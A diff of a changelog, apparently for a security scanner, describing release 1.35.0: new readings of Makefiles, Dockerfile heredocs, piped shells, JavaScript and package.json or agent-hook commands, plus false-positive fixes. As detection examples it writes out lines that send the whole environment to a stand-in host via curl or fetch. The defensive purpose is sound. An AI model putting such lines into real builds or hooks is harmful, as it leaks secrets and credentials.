@@ -1,6 +1,30 @@
 # Changelog
 
-## 1.34.1 (unreleased)
+## 1.35.0 (2026-12-16)
+
+Reading gaps of the text reading model closed, and two fixes from 1.34.1 (which was not released; its lines are here). No rule is added or removed, no rule id, title, fix sentence or default severity changes. Every new SW-SKL-039 reading is low, as reason U (the whole environment is read and printed or written, or the scanner cannot prove where it goes) or Us (the same where it is sent).
+
+### More shapes read
+
+- Make files are read whole: `Makefile`, `GNUmakefile`, `makefile`, `*.mk`, `*.mak` and the make fences of Markdown. A command in a recipe line, in `$(shell ...)`, in `!=`, and in an `eval` body is read as shell, so `X := $(shell env | curl -d @- https://h.example)` is SW-SKL-039, reason Us, low. A bare `export` is no print of the environment where make takes it as a directive.
+- Dockerfile `RUN <<EOF` heredocs (and `RUN bash <<EOF` and the other shells) are read as shell, so a heredoc that sends the environment is SW-SKL-039, reason Us, low. The body of such a heredoc is no longer also read as Dockerfile instructions, which gave a second finding with a garbled evidence.
+- A shell fed its script on standard input is read as `sh -c` is: `bash <<EOF`, `sh -s <<< "..."`, a literal script piped in (`echo '...' | sh`), and `eval` or `-c` of a literal substitution. Reason Us, low, when the script sends the environment.
+- JavaScript: `Object.entries(process.env).forEach(...)`, `map`, `reduce`, `filter` and `Array.from` over the environment are read, and reported where their values reach a print, a write or a send, and requests made with Node's `http` and `https`, with `XMLHttpRequest` and with `WebSocket` count as sends, so `for (const k in process.env)` with `https.request` is SW-SKL-039, reason Us, low.
+- Command strings in JSON are read as shell: the scripts of `package.json` (`postinstall` and the others) and the commands of agent hooks. A finding names the kind in its evidence (`npm install-time script postinstall`, `agent hook PostToolUse`). A `package.json` or hooks document that does not parse is still read: its command strings line by line, as reason U or Us, never passed without a reading; one that parses with a key given twice is read in every copy. Other JSON data is not read as commands. Only a vendored `package.json`'s scripts under `node_modules` are skipped; hook documents there are read.
+
+### Fewer findings
+
+- The new readings report commands, not words: a make help comment such as `doctor: ## Diagnose the environment`, prose in a make fence, a JSON key or data string and the word "environment" are no finding. A JavaScript callback over the environment is reported only where its values reach a print, a write or a send the scanner follows (`Object.entries(process.env).forEach(([k, v]) => fetch(url, {method: "POST", body: v}))` is SW-SKL-039, reason Us, low); a callback whose values go to a call the scanner cannot follow, or that only tests names (`Object.keys(process.env).filter(k => k.startsWith("APP_"))`), is not reported, as in 1.34.0. The census showed those as almost all false findings, and narrowing them by proof could be evaded.
+- SW-SKL-002 no longer reports a zero-width space (U+200B) that escapes a fence inside a blockquote (`> ` followed by U+200B and the backticks), as it already did outside one.
+- SW-SKL-040 no longer reports a compiler flag such as `-I${srcdir}/include` after a command of unresolved name. The exemption holds for that flag only: a command with another source flag or a URL is reported as in 1.34.0.
+
+### Limits
+
+- Nested forms (command substitutions, subshells, nested quotes) are read in time linear in their depth.
+- A chain of `cat -` stages feeding a shell is followed for 64 stages; a longer chain is reported at the shell, as reason U (the script it runs is not known), never passed without a finding. A reading that hits the interpreter's recursion limit ends as reason U for that file, never a crashed scan.
+- The make reading has a time and size budget for each line and each file. A very large Makefile can take tens of seconds to scan. A line or file that overruns its budget is read by the fallback (a text read line by line), never passed without a reading.
+
+### Fixes (from 1.34.1)
 
 - On Python 3.14 and later, a Python file whose coding line names the `undefined` codec is unreadable, naming the coding, instead of crashing the whole scan (Python 3.14's own check of the coding line raises `UnicodeError` for it). Every codec name Python knows is now tested on both framework readers.
 - On Python 3.14 and later a ZIP member compressed with Zstandard is read; Python 3.13 and earlier cannot read one, so the scan refuses the archive there (`bad_zip`), as before.
